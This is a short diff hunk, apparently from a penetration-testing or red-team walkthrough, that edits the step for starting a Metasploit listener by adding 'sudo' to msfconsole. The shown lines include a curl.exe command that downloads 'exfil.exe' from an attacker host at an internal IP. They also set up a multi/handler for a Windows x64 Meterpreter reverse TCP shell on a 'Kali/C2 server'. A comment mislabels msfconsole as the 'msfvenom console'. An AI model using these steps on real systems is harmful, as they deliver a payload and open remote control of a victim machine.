@@ -186,7 +186,7 @@ curl.exe http://10.0.17.39:8000/exfil.exe -o exfil.exe
 2. Start a listener on your Kali/C2 server:
 ```
 # open msfvenom console with sudo
-msfconsole -q
+sudo msfconsole -q
 
 use exploit/multi/handler
 set payload windows/x64/meterpreter/reverse_tcp
